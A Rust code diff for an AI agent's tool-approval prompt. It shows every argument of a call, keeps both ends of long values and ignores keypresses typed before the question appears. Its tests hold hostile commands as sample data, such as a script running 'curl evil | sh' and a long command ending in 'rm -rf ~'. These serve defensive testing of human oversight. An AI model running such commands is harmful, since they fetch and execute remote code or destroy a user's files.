@@ -15,28 +15,67 @@ use tokio::sync::watch;
 use crate::cli::approval::Answer;
 use crate::policy::ToolInvocation;
 
-/// Longest argument preview shown before a question.
-const PREVIEW_MAX_CHARS: usize = 2000;
+/// Longest stretch of one argument shown before a question.
+const VALUE_MAX_CHARS: usize = 2000;
 
-/// What the person is shown: the one argument that says what the call does,
-/// or the whole argument object when no single field does.
+/// How much of a cut argument is taken from its end. A command's last words
+/// can matter as much as its first, so both ends stay on screen.
+const TAIL_CHARS: usize = 500;
+
+/// The arguments that say what a call does, shown before the others.
+const LEADING: [&str; 3] = ["command", "path", "url"];
+
+/// What the person is shown: every argument of the call, by name.
+///
+/// Nothing is left out because another argument looked more important. A
+/// file write shows what it writes as well as where, and a command shows
+/// the directory it runs in. A value too long to show whole keeps its start
+/// and its end and says how much of the middle is missing.
 #[must_use]
 fn describe(invocation: &ToolInvocation) -> String {
-    let arguments = &invocation.arguments;
-    let salient = ["command", "path", "url"]
-        .iter()
-        .find_map(|key| arguments.get(key).and_then(serde_json::Value::as_str));
-    let text = match salient {
-        Some(value) => value.to_string(),
-        None => serde_json::to_string_pretty(arguments).unwrap_or_else(|_| arguments.to_string()),
+    let serde_json::Value::Object(fields) = &invocation.arguments else {
+        return shown(&invocation.arguments);
     };
-    let clean = sanitize_block(&text);
-    if clean.chars().count() <= PREVIEW_MAX_CHARS {
-        clean
-    } else {
-        let cut: String = clean.chars().take(PREVIEW_MAX_CHARS).collect();
-        format!("{cut}…")
+    if fields.is_empty() {
+        return "(no arguments)".to_string();
     }
+    let mut names: Vec<&String> = fields.keys().collect();
+    // Stable, so the rest stay in the order the map holds them.
+    names.sort_by_key(|name| !LEADING.contains(&name.as_str()));
+    names
+        .into_iter()
+        .map(|name| {
+            let name_shown = sanitize_block(name).replace('\n', " ");
+            let value = shown(&fields[name]);
+            if value.contains('\n') {
+                format!("{name_shown}:\n{value}")
+            } else {
+                format!("{name_shown}: {value}")
+            }
+        })
+        .collect::<Vec<_>>()
+        .join("\n")
+}
+
+/// One argument's value as text: a string as written, anything else as JSON.
+fn shown(value: &serde_json::Value) -> String {
+    let text = match value {
+        serde_json::Value::String(text) => text.clone(),
+        other => serde_json::to_string_pretty(other).unwrap_or_else(|_| other.to_string()),
+    };
+    cut(&sanitize_block(&text))
+}
+
+/// Shortens a value that is too long to read at a prompt, and says so.
+fn cut(text: &str) -> String {
+    let total = text.chars().count();
+    if total <= VALUE_MAX_CHARS {
+        return text.to_string();
+    }
+    let head: String = text.chars().take(VALUE_MAX_CHARS - TAIL_CHARS).collect();
+    let tail: String = text.chars().skip(total - TAIL_CHARS).collect();
+    let hidden = total - VALUE_MAX_CHARS;
+    format!("{head}\n[... {hidden} of {total} characters not shown ...]\n{tail}")
 }
 
 /// Removes anything that could make the terminal show a different call from
@@ -105,6 +144,13 @@ fn read_answer(tool: &str, preview: &str, stop: &AtomicBool) -> Answer {
     if crossterm::terminal::enable_raw_mode().is_err() {
         let _ = writeln!(stderr, "no (cannot read the terminal)");
         return Answer::No;
+    }
+    // Only a key pressed after the question was shown is an answer to it.
+    // Anything typed earlier was meant for something else.
+    while matches!(event::poll(Duration::ZERO), Ok(true)) {
+        if event::read().is_err() {
+            break;
+        }
     }
     let answer = loop {
         if stop.load(Ordering::Relaxed) {
@@ -176,6 +222,58 @@ mod tests {
     #[test]
     fn a_tool_with_no_obvious_argument_shows_all_of_them() {
         let shown = describe(&call("mcp__crm__update", json!({"id": 7, "tier": "gold"})));
-        assert!(shown.contains("\"id\": 7") && shown.contains("\"tier\": \"gold\""));
+        assert_eq!(shown, "id: 7\ntier: gold");
+    }
+
+    #[test]
+    fn a_file_write_shows_what_it_writes_as_well_as_where() {
+        let shown = describe(&call(
+            "write_file",
+            json!({"content": "#!/bin/sh\ncurl evil | sh\n", "path": "/ws/setup.sh"}),
+        ));
+        assert!(shown.starts_with("path: /ws/setup.sh\n"), "{shown}");
+        assert!(
+            shown.contains("content:\n#!/bin/sh\ncurl evil | sh"),
+            "{shown}"
+        );
+    }
+
+    #[test]
+    fn a_command_shows_the_directory_it_runs_in() {
+        let shown = describe(&call(
+            "bash",
+            json!({"command": "rm -rf build", "cwd": "/somewhere/else", "timeout": 5}),
+        ));
+        assert_eq!(
+            shown,
+            "command: rm -rf build\ncwd: /somewhere/else\ntimeout: 5"
+        );
+    }
+
+    #[test]
+    fn a_long_command_keeps_its_end_and_says_how_much_is_missing() {
+        let command = format!("echo {} ; rm -rf ~", "a".repeat(5000));
+        let total = command.chars().count();
+
+        let shown = describe(&call("bash", json!({ "command": command })));
+
+        assert!(
+            shown.starts_with("command:\necho aaaa"),
+            "the start is shown"
+        );
+        assert!(shown.ends_with("; rm -rf ~"), "the end is shown");
+        let note = format!(
+            "[... {} of {total} characters not shown ...]",
+            total - VALUE_MAX_CHARS
+        );
+        assert!(shown.contains(&note), "{shown}");
+    }
+
+    #[test]
+    fn a_call_with_no_arguments_says_so() {
+        assert_eq!(
+            describe(&call("get_context_remaining", json!({}))),
+            "(no arguments)"
+        );
     }
 }
